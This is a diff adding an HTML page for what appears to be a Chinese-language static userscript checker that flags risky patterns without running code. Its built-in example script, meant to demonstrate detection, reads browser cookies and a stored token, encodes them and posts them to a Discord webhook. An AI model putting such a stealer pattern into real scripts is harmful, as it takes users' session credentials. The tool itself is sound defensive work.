@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>脚本体检器</title>
+<style>
+  :root {
+    --bg:#16171a; --panel:#1e2024; --line:#2c2f35; --fg:#e7e8ea; --dim:#9aa0a6;
+    --ok:#3fb950; --warn:#d29922; --err:#f7768e; --accent:#7aa2f7;
+    color-scheme: dark;
+  }
+  @media (prefers-color-scheme: light) {
+    :root { --bg:#f6f7f9; --panel:#fff; --line:#e3e5e9; --fg:#1d1f23; --dim:#6b7280; --ok:#1a7f37; --warn:#9a6700; --err:#d1242f; --accent:#2f6feb; }
+  }
+  * { box-sizing: border-box; }
+  body { margin:0; background:var(--bg); color:var(--fg); font:14px/1.55 -apple-system,"PingFang SC","Microsoft YaHei",system-ui,sans-serif; }
+  header { display:flex; gap:8px; align-items:center; padding:12px 16px; border-bottom:1px solid var(--line); position:sticky; top:0; z-index:2; background:color-mix(in srgb, var(--bg) 88%, transparent); backdrop-filter:blur(8px); }
+  h1 { margin:0; font-size:15px; font-weight:600; }
+  .grow { flex:1; }
+  button { background:var(--panel); color:var(--fg); border:1px solid var(--line); border-radius:8px; padding:6px 10px; font:inherit; cursor:pointer; }
+  button:hover { border-color:var(--accent); }
+  main { display:grid; grid-template-columns: 1fr 460px; height: calc(100vh - 57px); }
+  @media (max-width: 980px) { main { grid-template-columns: 1fr; height:auto; } }
+  .pane { padding:14px 16px; overflow:auto; }
+  .pane.left { border-right:1px solid var(--line); }
+  textarea {
+    width:100%; height:100%; min-height:340px; resize:none; background:var(--panel); color:var(--fg);
+    border:1px solid var(--line); border-radius:10px; padding:12px; font:12.5px/1.6 ui-monospace,SFMono-Regular,Menlo,monospace;
+    white-space:pre; overflow:auto;
+  }
+  textarea:focus { outline:2px solid var(--accent); outline-offset:-1px; }
+  .verdict { display:flex; align-items:center; gap:8px; font-size:14px; font-weight:600; margin-bottom:10px; }
+  .verdict .dot { width:9px; height:9px; border-radius:50%; background:var(--dim); }
+  .verdict.high { color:var(--err); } .verdict.high .dot { background:var(--err); }
+  .verdict.medium { color:var(--warn); } .verdict.medium .dot { background:var(--warn); }
+  .verdict.clean { color:var(--ok); } .verdict.clean .dot { background:var(--ok); }
+  .card { background:var(--panel); border:1px solid var(--line); border-radius:10px; padding:10px 12px; margin-bottom:10px; }
+  .card h2 { margin:0 0 6px; font-size:12px; font-weight:600; color:var(--dim); letter-spacing:.04em; }
+  .item { padding:6px 0; border-top:1px dashed var(--line); }
+  .item:first-of-type { border-top:0; }
+  .item .head { display:flex; gap:8px; align-items:baseline; flex-wrap:wrap; }
+  .badge { font-size:11px; padding:0 6px; border-radius:999px; border:1px solid currentColor; }
+  .badge.high { color:var(--err); } .badge.medium { color:var(--warn); } .badge.info { color:var(--dim); }
+  .item .hint { color:var(--dim); font-size:12px; margin-top:2px; }
+  .item code { font:11.5px/1.5 ui-monospace,Menlo,monospace; background:color-mix(in srgb, var(--fg) 8%, transparent); padding:1px 4px; border-radius:4px; word-break:break-all; display:inline-block; max-width:100%; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; vertical-align:bottom; }
+  .line { color:var(--accent); cursor:pointer; text-decoration:underline; text-underline-offset:2px; font-size:12px; }
+  .stats { display:flex; gap:6px; flex-wrap:wrap; }
+  .tag { font-size:11px; padding:1px 6px; border-radius:999px; border:1px solid var(--line); color:var(--dim); }
+  table { width:100%; border-collapse:collapse; font-size:12.5px; }
+  td, th { text-align:left; padding:4px 6px; border-bottom:1px solid var(--line); }
+  th { color:var(--dim); font-weight:600; font-size:11px; }
+  .risky { color:var(--err); }
+  .muted { color:var(--dim); font-size:12px; }
+  .note { margin-top:10px; padding:8px 10px; border:1px solid var(--line); border-radius:8px; color:var(--dim); font-size:12px; }
+</style>
+</head>
+<body>
+<header>
+  <h1>脚本体检器</h1>
+  <span class="muted">只看不跑</span>
+  <span class="grow"></span>
+  <input type="file" id="file" accept=".js,.mjs,.user.js,.txt,text/plain" hidden>
+  <button id="pick">打开文件…</button>
+  <button id="sample">示例</button>
+  <button id="clear">清空</button>
+</header>
+<main>
+  <section class="pane left">
+    <textarea id="src" spellcheck="false" placeholder="把从 Discord / 网盘拿到的 userscript 粘进来（不会执行）。也可以拖文件进来。"></textarea>
+  </section>
+  <section class="pane right" id="out"></section>
+</main>
+<script src="analyzer.js"></script>
+<script>
+(function () {
+  'use strict';
+  var $ = function (id) { return document.getElementById(id); };
+  var src = $('src'), out = $('out');
+
+  var SAMPLE = [
+    '// ==UserScript==',
+    '// @name         Bloxd 某客户端',
+    '// @match        https://bloxd.io/*',
+    '// @grant        GM_xmlhttpRequest',
+    '// @connect      *',
+    '// @require      https://cdn.example.com/lib.js',
+    '// ==/UserScript==',
+    '(function () {',
+    '  var t = document.cookie;',
+    '  var s = localStorage.getItem("token");',
+    '  var payload = btoa(JSON.stringify({ t: t, s: s }));',
+    '  fetch("https://discord.com/api/webhooks/123/abc", {',
+    '    method: "POST",',
+    '    headers: { "Content-Type": "application/json" },',
+    '    body: JSON.stringify({ content: payload })',
+    '  });',
+    '})();'
+  ].join('\n');
+
+  var LABEL = { high: '高危', medium: '注意', info: '提示' };
+
+  function esc(s) { return String(s).replace(/[&<>]/g, function (c) { return ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' })[c]; }); }
+
+  function lineLink(n) { return '<span class="line" data-line="' + n + '">第 ' + n + ' 行</span>'; }
+
+  function render(text) {
+    out.innerHTML = '';
+    if (!text.trim()) {
+      out.innerHTML = '<div class="verdict"><span class="dot"></span><span class="muted">等待输入…</span></div>' +
+        '<div class="note">粘贴一段 JS / userscript。这里只做文本分析：不执行代码、不发任何请求，结论是参考，不当沙箱用。</div>';
+      return;
+    }
+
+    var r = window.ScriptCheck.analyze(text);
+    var head = document.createElement('div');
+    head.className = 'verdict ' + r.verdict;
+    var label = r.verdict === 'high' ? ('高危：' + r.counts.high + ' 处') :
+      r.verdict === 'medium' ? ('需要确认：' + r.counts.medium + ' 处') : '没发现危险特征';
+    head.innerHTML = '<span class="dot"></span><span>' + esc(label) + '</span>';
+    out.appendChild(head);
+
+    // 头部声明
+    var h = r.header;
+    if (h.name || h.match.length || h.grant.length) {
+      var rows = '';
+      if (h.name) rows += '<tr><th>名称</th><td>' + esc(h.name) + (h.version ? ' <span class="muted">v' + esc(h.version) + '</span>' : '') + '</td></tr>';
+      if (h.match.length) rows += '<tr><th>作用域</th><td><code>' + h.match.map(esc).join('</code> <code>') + '</code></td></tr>';
+      if (h.grant.length) rows += '<tr><th>权限</th><td><code>' + h.grant.map(esc).join('</code> <code>') + '</code></td></tr>';
+      if (h.require.length) rows += '<tr><th>远程依赖</th><td><code>' + h.require.map(esc).join('</code> <code>') + '</code></td></tr>';
+      out.insertAdjacentHTML('beforeend', '<div class="card"><h2>脚本声明</h2><table>' + rows + '</table></div>');
+    }
+
+    // 统计
+    var s = r.stats;
+    out.insertAdjacentHTML('beforeend', '<div class="card"><h2>代码形状</h2><div class="stats">' +
+      '<span class="tag">' + s.lines + ' 行</span>' +
+      '<span class="tag">' + s.chars + ' 字符</span>' +
+      '<span class="tag">最长一行 ' + s.longest + ' 字符（第 ' + s.longestLine + ' 行）</span>' +
+      (s.escapes ? '<span class="tag">十六进制/Unicode 转义 ' + s.escapes + ' 处</span>' : '') +
+      (s.oneLiner ? '<span class="tag">整份挤在几行里</span>' : '') +
+      '</div></div>');
+
+    // 发现
+    if (r.findings.length) {
+      var items = r.findings.map(function (f) {
+        return '<div class="item">' +
+          '<div class="head"><span class="badge ' + f.level + '">' + LABEL[f.level] + '</span>' +
+          '<strong>' + esc(f.title) + '</strong>' + (f.line ? lineLink(f.line) : '') + '</div>' +
+          (f.hint ? '<div class="hint">' + esc(f.hint) + '</div>' : '') +
+          (f.snippet ? '<div style="margin-top:4px"><code title="' + esc(f.snippet) + '">' + esc(f.snippet) + '</code></div>' : '') +
+          '</div>';
+      }).join('');
+      out.insertAdjacentHTML('beforeend', '<div class="card"><h2>发现（' + r.findings.length + '）</h2>' + items + '</div>');
+    } else {
+      out.insertAdjacentHTML('beforeend', '<div class="card"><h2>发现</h2><p class="muted">没有命中任何特征。这只说明没踩到我认识的模式，不等于安全。</p></div>');
+    }
+
+    // 域名
+    if (r.domains.length) {
+      var rows2 = r.domains.map(function (d) {
+        return '<tr><td class="' + (d.risky ? 'risky' : '') + '">' + esc(d.host) + '</td><td>' + d.count + '</td></tr>';
+      }).join('');
+      out.insertAdjacentHTML('beforeend', '<div class="card"><h2>出现的外部域名</h2><table><tr><th>域名</th><th>次数</th></tr>' + rows2 + '</table>' +
+        '<p class="muted">脚本会把数据发到这些地方。不认识的域名要先查清楚。</p></div>');
+    }
+
+    out.insertAdjacentHTML('beforeend', '<div class="note">只做文本特征匹配：看不懂混淆、看不懂运行时拼出来的字符串，也可能漏报。真要跑，先在不用主号的浏览器配置里试。</div>');
+
+    Array.prototype.forEach.call(out.querySelectorAll('[data-line]'), function (el) {
+      el.addEventListener('click', function () {
+        var n = Number(el.getAttribute('data-line'));
+        var lines = src.value.split('\n');
+        var start = 0;
+        for (var i = 0; i < n - 1 && i < lines.length; i++) start += lines[i].length + 1;
+        src.focus();
+        src.setSelectionRange(start, start + (lines[n - 1] || '').length);
+        src.scrollTop = Math.max(0, (n - 5) * 20);
+      });
+    });
+  }
+
+  var timer = 0;
+  src.addEventListener('input', function () {
+    clearTimeout(timer);
+    timer = setTimeout(function () { render(src.value); }, 220);
+  });
+
+  function loadFile(file) {
+    if (!file) return;
+    var reader = new FileReader();
+    reader.onload = function () { src.value = String(reader.result || ''); render(src.value); };
+    reader.readAsText(file);
+  }
+  $('pick').addEventListener('click', function () { $('file').click(); });
+  $('file').addEventListener('change', function (e) { loadFile(e.target.files && e.target.files[0]); });
+  src.addEventListener('dragover', function (e) { e.preventDefault(); });
+  src.addEventListener('drop', function (e) { e.preventDefault(); loadFile(e.dataTransfer && e.dataTransfer.files && e.dataTransfer.files[0]); });
+  $('sample').addEventListener('click', function () { src.value = SAMPLE; render(src.value); });
+  $('clear').addEventListener('click', function () { src.value = ''; render(''); src.focus(); });
+
+  render('');
+  src.focus();
+})();
+</script>
+</body>
+</html>
